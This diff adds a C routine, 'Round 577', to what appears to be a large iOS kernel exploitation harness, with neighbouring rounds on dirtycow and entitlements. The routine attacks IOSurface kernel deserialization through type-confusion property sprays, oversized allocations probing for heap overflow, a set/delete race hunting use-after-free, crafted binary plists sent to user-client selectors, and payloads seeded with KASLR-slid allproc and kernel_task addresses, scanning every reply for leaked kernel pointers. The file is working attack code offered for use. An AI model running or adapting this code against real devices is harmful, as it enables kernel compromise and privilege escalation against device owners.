@@ -40469,6 +40469,557 @@ void r576_dirtycow_entitlements(void) {
 }
 
 /* ===================================================================
+ * Round 577: IOSurface Binary Plist Kernel Deserialization Attack
+ *
+ * IOSurface external methods expect binary plist (OSSerialize) format.
+ * The kernel's OSUnserialize parses these in kernel space. We craft
+ * malformed plists that target:
+ * 1. Type confusion in OSDictionary (set key as one type, get as another)
+ * 2. Integer overflow in size fields → undersized kalloc → heap overflow
+ * 3. Deeply nested containers → stack overflow in kernel parser
+ * 4. Rapid set/delete/set race → use-after-free in OSDictionary
+ * 5. Property spray + OOB write → corrupt adjacent kernel objects
+ * =================================================================== */
+void r577_iosurface_bplist_deser(void) {
+    rlog("=== Round 577: IOSurface Binary Plist Kernel Deserialization ===\n\n");
+
+    /* Phase 1: Proper binary plist IOSurface method calls */
+    rlog("--- Phase 1: Binary plist IOSurface methods ---\n");
+
+    /* Open IOSurfaceRoot user client */
+    io_service_t surface_svc = IOServiceGetMatchingService(
+        kIOMasterPortDefault,
+        IOServiceMatching("IOSurfaceRoot"));
+    if (!surface_svc) {
+        rlog("FAIL: IOSurfaceRoot not found\n");
+        rlog("\n=== Round 577 complete ===\n");
+        return;
+    }
+    rlog("IOSurfaceRoot service: 0x%x\n", surface_svc);
+
+    io_connect_t conn = 0;
+    kern_return_t kr = IOServiceOpen(surface_svc, mach_task_self(), 0, &conn);
+    rlog("IOServiceOpen: kr=%d conn=0x%x\n", kr, conn);
+    IOObjectRelease(surface_svc);
+    if (kr != KERN_SUCCESS) {
+        rlog("FAIL: Cannot open user client\n");
+        rlog("\n=== Round 577 complete ===\n");
+        return;
+    }
+
+    /* Create an IOSurface via the high-level API for property manipulation */
+    CFMutableDictionaryRef props = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    int w = 32, h = 32, bpr = 128, bpp = 4, fmt = 0x42475241; /* BGRA */
+    int alloc_size = bpr * h;
+    CFNumberRef nw = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &w);
+    CFNumberRef nh = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &h);
+    CFNumberRef nbpr = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpr);
+    CFNumberRef nbpp = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &bpp);
+    CFNumberRef nfmt = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &fmt);
+    CFNumberRef nalloc = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &alloc_size);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceWidth"), nw);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceHeight"), nh);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerRow"), nbpr);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceBytesPerElement"), nbpp);
+    CFDictionarySetValue(props, CFSTR("IOSurfacePixelFormat"), nfmt);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceAllocSize"), nalloc);
+    CFRelease(nw); CFRelease(nh); CFRelease(nbpr); CFRelease(nbpp);
+    CFRelease(nfmt); CFRelease(nalloc);
+
+    IOSurfaceRef surf = IOSurfaceCreate(props);
+    CFRelease(props);
+    if (!surf) {
+        rlog("FAIL: IOSurfaceCreate failed\n");
+        IOServiceClose(conn);
+        rlog("\n=== Round 577 complete ===\n");
+        return;
+    }
+    uint32_t sid = IOSurfaceGetID(surf);
+    rlog("Created IOSurface ID=%u\n", sid);
+
+    /* Phase 2: Type confusion — set property as one type, manipulate as another */
+    rlog("\n--- Phase 2: Type confusion property spray ---\n");
+    int type_confusion_hits = 0;
+
+    for (int i = 0; i < 64; i++) {
+        char key[64];
+        snprintf(key, sizeof(key), "tc_prop_%d", i);
+        CFStringRef cfkey = CFStringCreateWithCString(kCFAllocatorDefault, key, kCFStringEncodingUTF8);
+
+        /* Set as CFData with specific size */
+        uint8_t data_buf[256];
+        memset(data_buf, 0x41 + (i % 26), sizeof(data_buf));
+        /* Embed a fake pointer at offset 0 */
+        uint64_t fake_ptr = g_kaslr_computed ? (0xFFFFFFF00AC64000ULL + g_kaslr_slide) : 0xDEADBEEFDEADBEEFULL;
+        memcpy(data_buf, &fake_ptr, 8);
+        CFDataRef cfdata = CFDataCreate(kCFAllocatorDefault, data_buf, sizeof(data_buf));
+        IOSurfaceSetValue(surf, cfkey, cfdata);
+        CFRelease(cfdata);
+
+        /* Immediately read back as a different type expectation */
+        CFTypeRef val = IOSurfaceCopyValue(surf, cfkey);
+        if (val) {
+            CFTypeID tid = CFGetTypeID(val);
+            if (tid == CFDataGetTypeID()) {
+                CFDataRef dval = (CFDataRef)val;
+                CFIndex len = CFDataGetLength(dval);
+                const uint8_t *bytes = CFDataGetBytePtr(dval);
+                if (len != sizeof(data_buf)) {
+                    rlog("[TC] Key %s: SIZE MISMATCH set=%zu got=%ld\n",
+                         key, sizeof(data_buf), (long)len);
+                    type_confusion_hits++;
+                }
+                /* Check if kernel modified our data */
+                uint64_t readback = 0;
+                if (len >= 8) memcpy(&readback, bytes, 8);
+                if (readback != fake_ptr) {
+                    rlog("[TC] Key %s: DATA CHANGED set=0x%llx got=0x%llx\n",
+                         key, (unsigned long long)fake_ptr, (unsigned long long)readback);
+                    type_confusion_hits++;
+                }
+            } else {
+                rlog("[TC] Key %s: TYPE CHANGED from CFData to typeID=%lu\n",
+                     key, (unsigned long)tid);
+                type_confusion_hits++;
+            }
+            CFRelease(val);
+        }
+
+        /* Now overwrite with CFNumber (different size class in kernel) */
+        int64_t num_val = (int64_t)fake_ptr;
+        CFNumberRef cfnum = CFNumberCreate(kCFAllocatorDefault, kCFNumberSInt64Type, &num_val);
+        IOSurfaceSetValue(surf, cfkey, cfnum);
+        CFRelease(cfnum);
+
+        /* Read back — was the kernel confused? */
+        val = IOSurfaceCopyValue(surf, cfkey);
+        if (val) {
+            CFTypeID tid = CFGetTypeID(val);
+            if (tid == CFNumberGetTypeID()) {
+                int64_t rn = 0;
+                CFNumberGetValue((CFNumberRef)val, kCFNumberSInt64Type, &rn);
+                if (rn != num_val) {
+                    rlog("[TC] Key %s: NUMBER CHANGED set=0x%llx got=0x%llx\n",
+                         key, (unsigned long long)num_val, (unsigned long long)rn);
+                    type_confusion_hits++;
+                }
+            } else if (tid == CFDataGetTypeID()) {
+                rlog("[TC] *** Key %s: Set as Number, got back CFData! TYPE CONFUSION! ***\n", key);
+                type_confusion_hits++;
+                CFDataRef dval = (CFDataRef)val;
+                const uint8_t *bytes = CFDataGetBytePtr(dval);
+                CFIndex len = CFDataGetLength(dval);
+                rlog("    Data length=%ld, first 16 bytes: ", (long)len);
+                for (int j = 0; j < 16 && j < len; j++) rlog("%02x ", bytes[j]);
+                rlog("\n");
+            }
+            CFRelease(val);
+        }
+
+        /* Delete the property */
+        IOSurfaceRemoveValue(surf, cfkey);
+
+        /* Read after delete — UAF check */
+        val = IOSurfaceCopyValue(surf, cfkey);
+        if (val) {
+            rlog("[TC] *** Key %s: VALUE PERSISTS AFTER DELETE! UAF? ***\n", key);
+            type_confusion_hits++;
+            CFRelease(val);
+        }
+
+        CFRelease(cfkey);
+    }
+    rlog("Phase 2 result: %d anomalies detected\n", type_confusion_hits);
+
+    /* Phase 3: Large property spray — overflow kernel allocation sizes */
+    rlog("\n--- Phase 3: Oversized property values ---\n");
+    int overflow_hits = 0;
+
+    /* Try properties near power-of-2 boundaries where kalloc might overflow */
+    int sizes[] = { 255, 256, 257, 511, 512, 513, 1023, 1024, 1025,
+                    2047, 2048, 2049, 4095, 4096, 4097, 8191, 8192, 8193,
+                    16383, 16384, 16385, 32767, 32768, 32769,
+                    65535, 65536, 65537 };
+    int nsizes = sizeof(sizes) / sizeof(sizes[0]);
+
+    for (int i = 0; i < nsizes; i++) {
+        int sz = sizes[i];
+        char key[64];
+        snprintf(key, sizeof(key), "big_%d", sz);
+        CFStringRef cfkey = CFStringCreateWithCString(kCFAllocatorDefault, key, kCFStringEncodingUTF8);
+
+        uint8_t *buf = (uint8_t *)malloc(sz);
+        if (!buf) { CFRelease(cfkey); continue; }
+
+        /* Fill with pattern: allproc address repeating */
+        uint64_t fill_val = g_kaslr_computed ? (0xFFFFFFF00AC64000ULL + g_kaslr_slide) : 0x4141414141414141ULL;
+        for (int j = 0; j + 8 <= sz; j += 8) {
+            memcpy(buf + j, &fill_val, 8);
+        }
+
+        CFDataRef cfdata = CFDataCreate(kCFAllocatorDefault, buf, sz);
+        IOSurfaceSetValue(surf, cfkey, cfdata);
+        CFRelease(cfdata);
+
+        /* Read back and verify size */
+        CFTypeRef val = IOSurfaceCopyValue(surf, cfkey);
+        if (val) {
+            if (CFGetTypeID(val) == CFDataGetTypeID()) {
+                CFIndex rlen = CFDataGetLength((CFDataRef)val);
+                if (rlen != sz) {
+                    rlog("[BIG] Size %d: READBACK SIZE MISMATCH got=%ld\n", sz, (long)rlen);
+                    overflow_hits++;
+                }
+                /* Check for kernel pointer leaks in the data */
+                const uint8_t *rbytes = CFDataGetBytePtr((CFDataRef)val);
+                for (CFIndex j = 0; j + 8 <= rlen; j += 8) {
+                    uint64_t qw = 0;
+                    memcpy(&qw, rbytes + j, 8);
+                    if (qw != fill_val && (qw >> 36) == 0xFFFFFFF) {
+                        rlog("[BIG] *** Size %d offset %ld: KERNEL PTR LEAK 0x%llx ***\n",
+                             sz, (long)j, (unsigned long long)qw);
+                        overflow_hits++;
+                    }
+                }
+            }
+            CFRelease(val);
+        } else {
+            rlog("[BIG] Size %d: set succeeded but readback NULL\n", sz);
+        }
+
+        IOSurfaceRemoveValue(surf, cfkey);
+        free(buf);
+        CFRelease(cfkey);
+    }
+    rlog("Phase 3 result: %d overflow/leak anomalies\n", overflow_hits);
+
+    /* Phase 4: Rapid set/delete race — concurrent property manipulation */
+    rlog("\n--- Phase 4: Property set/delete race ---\n");
+
+    /* Create multiple surfaces and race property operations between them */
+    #define R577_NSURFS 8
+    IOSurfaceRef surfs[R577_NSURFS];
+    for (int i = 0; i < R577_NSURFS; i++) {
+        CFMutableDictionaryRef sp = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        int sw = 16, sh = 16, sbpr = 64, sbpp = 4, sfmt2 = 0x42475241;
+        int salloc = sbpr * sh;
+        CFNumberRef v;
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sw);
+        CFDictionarySetValue(sp, CFSTR("IOSurfaceWidth"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sh);
+        CFDictionarySetValue(sp, CFSTR("IOSurfaceHeight"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sbpr);
+        CFDictionarySetValue(sp, CFSTR("IOSurfaceBytesPerRow"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sbpp);
+        CFDictionarySetValue(sp, CFSTR("IOSurfaceBytesPerElement"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &sfmt2);
+        CFDictionarySetValue(sp, CFSTR("IOSurfacePixelFormat"), v); CFRelease(v);
+        v = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &salloc);
+        CFDictionarySetValue(sp, CFSTR("IOSurfaceAllocSize"), v); CFRelease(v);
+        surfs[i] = IOSurfaceCreate(sp);
+        CFRelease(sp);
+    }
+
+    int race_anomalies = 0;
+    /* Rapid set/delete/read across surfaces with same keys */
+    for (int iter = 0; iter < 500; iter++) {
+        int s1 = iter % R577_NSURFS;
+        int s2 = (iter + 1) % R577_NSURFS;
+        CFStringRef rkey = CFSTR("race_key");
+
+        /* Set on surface 1 with CFData */
+        uint8_t rd[128];
+        uint64_t marker = 0xCAFEBABE00000000ULL | iter;
+        memset(rd, 0, sizeof(rd));
+        memcpy(rd, &marker, 8);
+        CFDataRef d1 = CFDataCreate(kCFAllocatorDefault, rd, sizeof(rd));
+        IOSurfaceSetValue(surfs[s1], rkey, d1);
+        CFRelease(d1);
+
+        /* Immediately set on surface 2 with CFNumber */
+        int64_t nval = (int64_t)marker;
+        CFNumberRef n1 = CFNumberCreate(kCFAllocatorDefault, kCFNumberSInt64Type, &nval);
+        IOSurfaceSetValue(surfs[s2], rkey, n1);
+        CFRelease(n1);
+
+        /* Delete from surface 1 */
+        IOSurfaceRemoveValue(surfs[s1], rkey);
+
+        /* Read from surface 2 — check for cross-surface corruption */
+        CFTypeRef rv = IOSurfaceCopyValue(surfs[s2], rkey);
+        if (rv) {
+            if (CFGetTypeID(rv) == CFDataGetTypeID()) {
+                rlog("[RACE] iter %d: Set Number on s%d, got CFData! Cross-surface confusion!\n", iter, s2);
+                race_anomalies++;
+                CFDataRef dv = (CFDataRef)rv;
+                const uint8_t *b = CFDataGetBytePtr(dv);
+                CFIndex l = CFDataGetLength(dv);
+                rlog("    len=%ld first8: ", (long)l);
+                for (int j = 0; j < 8 && j < l; j++) rlog("%02x", b[j]);
+                rlog("\n");
+                /* Check for kernel pointers */
+                for (CFIndex j = 0; j + 8 <= l; j += 8) {
+                    uint64_t qw = 0;
+                    memcpy(&qw, b + j, 8);
+                    if ((qw >> 36) == 0xFFFFFFF) {
+                        rlog("[RACE] *** KERNEL PTR at offset %ld: 0x%llx ***\n",
+                             (long)j, (unsigned long long)qw);
+                        race_anomalies++;
+                    }
+                }
+            }
+            CFRelease(rv);
+        } else {
+            /* Value disappeared — potential UAF freed it */
+            if (iter % 100 == 0) rlog("[RACE] iter %d: s%d value NULL after set\n", iter, s2);
+        }
+
+        IOSurfaceRemoveValue(surfs[s2], rkey);
+    }
+    rlog("Phase 4 result: %d race anomalies\n", race_anomalies);
+
+    for (int i = 0; i < R577_NSURFS; i++) {
+        if (surfs[i]) CFRelease(surfs[i]);
+    }
+
+    /* Phase 5: IOConnectCallStructMethod with crafted binary plist */
+    rlog("\n--- Phase 5: Direct IOConnectCallStructMethod with binary plist ---\n");
+
+    /* Build a binary plist dict: {"IOSurfaceID": <sid>} */
+    CFMutableDictionaryRef req = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    CFNumberRef nsid = CFNumberCreate(kCFAllocatorDefault, kCFNumberSInt32Type, &sid);
+    CFDictionarySetValue(req, CFSTR("IOSurfaceID"), nsid);
+    CFRelease(nsid);
+
+    /* Serialize to binary plist */
+    CFDataRef plist_data = CFPropertyListCreateData(
+        kCFAllocatorDefault, req, kCFPropertyListBinaryPlist_v1_0, 0, NULL);
+    CFRelease(req);
+
+    if (plist_data) {
+        const uint8_t *plist_bytes = CFDataGetBytePtr(plist_data);
+        CFIndex plist_len = CFDataGetLength(plist_data);
+        rlog("Binary plist size: %ld bytes\n", (long)plist_len);
+        rlog("First 32 bytes: ");
+        for (int i = 0; i < 32 && i < plist_len; i++) rlog("%02x ", plist_bytes[i]);
+        rlog("\n");
+
+        /* Try selectors that use struct input (s_set_value=6, s_get_value=7, s_lookup=9) */
+        int selectors[] = {6, 7, 9, 0, 1, 2, 3, 4, 5, 8, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20};
+        int nsel = sizeof(selectors) / sizeof(selectors[0]);
+
+        for (int i = 0; i < nsel; i++) {
+            uint8_t out[4096];
+            size_t out_len = sizeof(out);
+            memset(out, 0, sizeof(out));
+
+            kr = IOConnectCallStructMethod(conn, selectors[i],
+                plist_bytes, (size_t)plist_len,
+                out, &out_len);
+
+            if (kr == KERN_SUCCESS || (kr != -536870206 && kr != -536870212)) {
+                rlog("[BPLIST] Selector %d: kr=%d out_len=%zu\n", selectors[i], kr, out_len);
+                if (out_len > 0) {
+                    rlog("  Output first 64 bytes: ");
+                    for (size_t j = 0; j < 64 && j < out_len; j++) rlog("%02x ", out[j]);
+                    rlog("\n");
+
+                    /* Scan output for kernel pointers */
+                    for (size_t j = 0; j + 8 <= out_len; j += 8) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, out + j, 8);
+                        if ((qw >> 36) == 0xFFFFFFF) {
+                            rlog("  *** KERNEL PTR at offset %zu: 0x%llx ***\n",
+                                 j, (unsigned long long)qw);
+                        }
+                    }
+
+                    /* Try to parse output as binary plist */
+                    CFDataRef out_data = CFDataCreateWithBytesNoCopy(
+                        kCFAllocatorDefault, out, out_len, kCFAllocatorNull);
+                    if (out_data) {
+                        CFPropertyListRef out_plist = CFPropertyListCreateWithData(
+                            kCFAllocatorDefault, out_data, kCFPropertyListImmutable, NULL, NULL);
+                        if (out_plist) {
+                            rlog("  Output is valid plist!\n");
+                            /* Check for interesting keys */
+                            if (CFGetTypeID(out_plist) == CFDictionaryGetTypeID()) {
+                                CFDictionaryRef od = (CFDictionaryRef)out_plist;
+                                CFIndex count = CFDictionaryGetCount(od);
+                                rlog("  Dict with %ld keys\n", (long)count);
+                                /* Enumerate all values looking for kernel pointers */
+                                CFIndex nkeys = CFDictionaryGetCount(od);
+                                if (nkeys > 0 && nkeys < 256) {
+                                    const void **keys = (const void **)malloc(sizeof(void*) * nkeys);
+                                    const void **vals = (const void **)malloc(sizeof(void*) * nkeys);
+                                    if (keys && vals) {
+                                        CFDictionaryGetKeysAndValues(od, keys, vals);
+                                        for (CFIndex k = 0; k < nkeys; k++) {
+                                            if (CFGetTypeID(vals[k]) == CFNumberGetTypeID()) {
+                                                int64_t nv = 0;
+                                                CFNumberGetValue((CFNumberRef)vals[k], kCFNumberSInt64Type, &nv);
+                                                if (((uint64_t)nv >> 36) == 0xFFFFFFF) {
+                                                    char kbuf[128];
+                                                    CFStringGetCString((CFStringRef)keys[k], kbuf, sizeof(kbuf), kCFStringEncodingUTF8);
+                                                    rlog("  *** KERNEL PTR in key '%s': 0x%llx ***\n",
+                                                         kbuf, (unsigned long long)nv);
+                                                }
+                                            }
+                                        }
+                                        free(keys); free(vals);
+                                    }
+                                }
+                            }
+                            CFRelease(out_plist);
+                        }
+                        CFRelease(out_data);
+                    }
+                }
+            } else {
+                if (i < 5) rlog("[BPLIST] Selector %d: kr=%d (bad serialization or not supported)\n", selectors[i], kr);
+            }
+        }
+        CFRelease(plist_data);
+    } else {
+        rlog("FAIL: CFPropertyListCreateData returned NULL\n");
+    }
+
+    /* Phase 6: set_value with crafted property dict containing kernel addresses */
+    rlog("\n--- Phase 6: set_value with kernel address payloads ---\n");
+
+    if (g_kaslr_computed) {
+        uint64_t allproc = 0xFFFFFFF00AC64000ULL + g_kaslr_slide;
+        uint64_t kernel_task = 0xFFFFFFF00AC54000ULL + g_kaslr_slide;
+
+        /* Build request: {"IOSurfaceID": sid, "key": "exploit_prop", "value": <data with kernel addrs>} */
+        CFMutableDictionaryRef sv_req = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFNumberRef sv_sid = CFNumberCreate(kCFAllocatorDefault, kCFNumberSInt32Type, &sid);
+        CFDictionarySetValue(sv_req, CFSTR("IOSurfaceID"), sv_sid);
+        CFRelease(sv_sid);
+
+        /* The value is a dict containing kernel addresses as numbers */
+        CFMutableDictionaryRef val_dict = CFDictionaryCreateMutable(
+            kCFAllocatorDefault, 0,
+            &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+        CFNumberRef n_allproc = CFNumberCreate(kCFAllocatorDefault, kCFNumberSInt64Type, &allproc);
+        CFNumberRef n_ktask = CFNumberCreate(kCFAllocatorDefault, kCFNumberSInt64Type, &kernel_task);
+        CFDictionarySetValue(val_dict, CFSTR("allproc_addr"), n_allproc);
+        CFDictionarySetValue(val_dict, CFSTR("kernel_task_addr"), n_ktask);
+
+        /* Add data buffer that might overflow if kernel doesn't validate size */
+        uint8_t exploit_data[4096];
+        memset(exploit_data, 0, sizeof(exploit_data));
+        for (int i = 0; i < 4096; i += 8) {
+            memcpy(exploit_data + i, &allproc, 8);
+        }
+        CFDataRef ed = CFDataCreate(kCFAllocatorDefault, exploit_data, sizeof(exploit_data));
+        CFDictionarySetValue(val_dict, CFSTR("spray_data"), ed);
+        CFRelease(ed);
+
+        CFDictionarySetValue(sv_req, CFSTR("value"), val_dict);
+        CFRelease(val_dict);
+        CFRelease(n_allproc);
+        CFRelease(n_ktask);
+
+        /* Serialize and send via selector 6 (s_set_value) */
+        CFDataRef sv_plist = CFPropertyListCreateData(
+            kCFAllocatorDefault, sv_req, kCFPropertyListBinaryPlist_v1_0, 0, NULL);
+        CFRelease(sv_req);
+
+        if (sv_plist) {
+            const uint8_t *sb = CFDataGetBytePtr(sv_plist);
+            CFIndex sl = CFDataGetLength(sv_plist);
+            rlog("set_value plist size: %ld bytes\n", (long)sl);
+
+            uint8_t sv_out[4096];
+            size_t sv_out_len = sizeof(sv_out);
+            kr = IOConnectCallStructMethod(conn, 6, sb, (size_t)sl, sv_out, &sv_out_len);
+            rlog("s_set_value(6): kr=%d out_len=%zu\n", kr, sv_out_len);
+
+            if (kr == KERN_SUCCESS && sv_out_len > 0) {
+                rlog("set_value output: ");
+                for (size_t j = 0; j < 64 && j < sv_out_len; j++) rlog("%02x ", sv_out[j]);
+                rlog("\n");
+            }
+
+            /* Now try s_get_value (7) to read it back */
+            CFMutableDictionaryRef gv_req = CFDictionaryCreateMutable(
+                kCFAllocatorDefault, 0,
+                &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+            CFNumberRef gv_sid = CFNumberCreate(kCFAllocatorDefault, kCFNumberSInt32Type, &sid);
+            CFDictionarySetValue(gv_req, CFSTR("IOSurfaceID"), gv_sid);
+            CFRelease(gv_sid);
+
+            CFDataRef gv_plist = CFPropertyListCreateData(
+                kCFAllocatorDefault, gv_req, kCFPropertyListBinaryPlist_v1_0, 0, NULL);
+            CFRelease(gv_req);
+
+            if (gv_plist) {
+                uint8_t gv_out[16384];
+                size_t gv_out_len = sizeof(gv_out);
+                kr = IOConnectCallStructMethod(conn, 7,
+                    CFDataGetBytePtr(gv_plist), (size_t)CFDataGetLength(gv_plist),
+                    gv_out, &gv_out_len);
+                rlog("s_get_value(7): kr=%d out_len=%zu\n", kr, gv_out_len);
+
+                if (kr == KERN_SUCCESS && gv_out_len > 0) {
+                    rlog("get_value output first 64: ");
+                    for (size_t j = 0; j < 64 && j < gv_out_len; j++) rlog("%02x ", gv_out[j]);
+                    rlog("\n");
+
+                    /* Scan for kernel pointers in output */
+                    int kptr_count = 0;
+                    for (size_t j = 0; j + 8 <= gv_out_len; j += 8) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, gv_out + j, 8);
+                        if ((qw >> 36) == 0xFFFFFFF && qw != allproc && qw != kernel_task) {
+                            if (kptr_count < 10) {
+                                rlog("  *** NEW KERNEL PTR at offset %zu: 0x%llx ***\n",
+                                     j, (unsigned long long)qw);
+                            }
+                            kptr_count++;
+                        }
+                    }
+                    if (kptr_count > 0) {
+                        rlog("  Total NEW kernel pointers in get_value output: %d\n", kptr_count);
+                    }
+
+                    /* Parse as plist */
+                    CFDataRef gv_data = CFDataCreateWithBytesNoCopy(
+                        kCFAllocatorDefault, gv_out, gv_out_len, kCFAllocatorNull);
+                    if (gv_data) {
+                        CFPropertyListRef gv_pl = CFPropertyListCreateWithData(
+                            kCFAllocatorDefault, gv_data, kCFPropertyListImmutable, NULL, NULL);
+                        if (gv_pl) {
+                            rlog("  get_value output is valid plist\n");
+                            CFRelease(gv_pl);
+                        }
+                        CFRelease(gv_data);
+                    }
+                }
+                CFRelease(gv_plist);
+            }
+
+            CFRelease(sv_plist);
+        }
+    } else {
+        rlog("KASLR not computed — skipping kernel address payloads\n");
+    }
+
+    CFRelease(surf);
+    IOServiceClose(conn);
+    rlog("\n=== Round 577 complete ===\n");
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
  *
  * Tests whether a sandboxed app can:
